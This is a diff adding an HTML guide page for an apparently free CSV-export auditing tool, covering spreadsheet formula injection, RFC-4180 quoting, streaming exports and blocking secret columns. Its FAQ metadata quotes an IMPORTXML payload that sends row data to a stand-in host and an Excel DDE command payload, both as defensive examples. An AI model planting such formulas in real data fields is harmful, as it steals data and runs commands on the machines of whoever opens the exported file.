@@ -1,0 +1,93 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>CSV Formula Injection (Excel DDE / IMPORTXML), RFC-4180 Quoting &amp; Export OOM Guide (2026) — CsvGuard</title>
+  <meta name="description" content="Harden SaaS admin &amp; billing CSV exports against =CMD Excel DDE RCE, Google Sheets IMPORTXML data exfiltration, .join(',') column corruption, findMany() OOMs &amp; secret leaks.">
+  <link rel="canonical" href="https://youthmy11-ai.github.io/csv-formula-injection-dde-rfc4180-streaming-export-guide.html">
+  <meta property="og:title" content="CSV Formula Injection (DDE / IMPORTXML), RFC-4180 & Export OOM Guide">
+  <meta property="og:description" content="Audit SaaS admin CSV & billing exports 100% locally in RAM.">
+  <meta property="og:url" content="https://youthmy11-ai.github.io/csv-formula-injection-dde-rfc4180-streaming-export-guide.html">
+  <meta property="og:type" content="website">
+  <meta name="twitter:card" content="summary_large_image">
+  <link rel="stylesheet" href="assets/styles.css">
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@type": "SoftwareApplication",
+    "name": "CsvGuard & Spreadsheet Formula-Injection (DDE), RFC-4180 & Export OOM Studio",
+    "applicationCategory": "SecurityApplication",
+    "operatingSystem": "Web, Windows, macOS, Linux",
+    "url": "https://youthmy11-ai.github.io/csv-formula-injection-dde-rfc4180-streaming-export-guide.html",
+    "offers": {
+      "@type": "Offer",
+      "price": "0",
+      "priceCurrency": "USD"
+    }
+  }
+  </script>
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org",
+    "@graph": [
+      {
+        "@type": "TechArticle",
+        "headline": "Eliminating CSV Formula Injection (=CMD DDE & IMPORTXML), Broken .join(',') Quoting & Admin Export OOM Crashes",
+        "url": "https://youthmy11-ai.github.io/csv-formula-injection-dde-rfc4180-streaming-export-guide.html"
+      },
+      {
+        "@type": "FAQPage",
+        "mainEntity": [
+          {
+            "@type": "Question",
+            "name": "How can a customer's signup name compromise a finance admin's laptop via a CSV export?",
+            "acceptedAnswer": {
+              "@type": "Answer",
+              "text": "If an attacker sets their display name to '=IMPORTXML(\"https://evil.io/?d=\"&A2:Z2, \"//a\")' or '=CMD|\" /C calc\"!A0' and the CSV exporter does not prefix '=', '+', '-', '@', '\\t', and '\\r' cells with a leading apostrophe, Excel or Google Sheets evaluates the formula as soon as an admin opens the exported report."
+            }
+          }
+        ]
+      }
+    ]
+  }
+  </script>
+</head>
+<body>
+  <header class="fs-header">
+    <div class="fs-container fs-nav">
+      <a href="index.html" class="fs-brand">
+        <span class="fs-brand-mark">FS</span>
+        <span>ForgeSuite <strong>CsvGuard Guide</strong></span>
+      </a>
+      <nav class="fs-nav-links">
+        <a href="index.html">← Suite Hub</a>
+        <a href="csvguard.html">Open CsvGuard Web →</a>
+        <a href="downloads/CsvGuard-Studio-v1.0.0.zip">Desktop 100-File ZIP ↓</a>
+        <a href="index.html#pricing">Pro ($15 / $35)</a>
+      </nav>
+    </div>
+  </header>
+
+  <main class="fs-section">
+    <div class="fs-container" style="max-width:920px;">
+      <span class="fs-badge fs-badge-success">GUIDE #78 · EXCEL DDE · IMPORTXML · RFC-4180 QUOTE_ALL · CURSOR STREAMING</span>
+      <h1 style="margin-top:10px;">Hardening SaaS Admin, CRM &amp; Finance CSV Exports Against Formula Injection &amp; OOM Crashes</h1>
+      <p class="fs-lead">Neutralize `=`, `+`, `-`, `@`, `\t`, and `\r` prefixes, serialize with RFC-4180 `QUOTE_ALL`, stream rows via `fetchmany()` cursors, and project an explicit allowlist of non-secret columns.</p>
+      <div class="cb-panel" style="margin-top:20px;">
+        <h2>4 Export Guardrails Enforced by CsvGuard</h2>
+        <ul class="fs-feature-list">
+          <li><strong>OWASP Formula-Prefix Neutralization</strong>: Prepends `'` before `=`, `+`, `-`, `@`, `\t`, and `\r` cells to stop Excel DDE &amp; `IMPORTXML` exfiltration.</li>
+          <li><strong>Strict RFC-4180 `QUOTE_ALL` Serialization</strong>: Replaces fragile `.join(",")` templates that break on commas, quotes, and CRLF newlines.</li>
+          <li><strong>Bounded Cursor / Batch Streaming</strong>: Prevents `prisma.user.findMany()` or `fetchall()` from crashing production workers on large tables.</li>
+          <li><strong>Credential &amp; Secret Column Blocking</strong>: Flags accidental export of `password_hash`, `totp_secret`, `refresh_token`, and `ssn` fields.</li>
+        </ul>
+        <div class="fs-card-actions" style="margin-top:14px;">
+          <a href="csvguard.html" class="fs-btn fs-btn-primary">Audit CSV Exporter in Browser →</a>
+          <a href="downloads/CsvGuard-Studio-v1.0.0.zip" class="fs-btn fs-btn-secondary">Download 100-File Desktop CLI/GUI ↓</a>
+        </div>
+      </div>
+    </div>
+  </main>
+</body>
+</html>
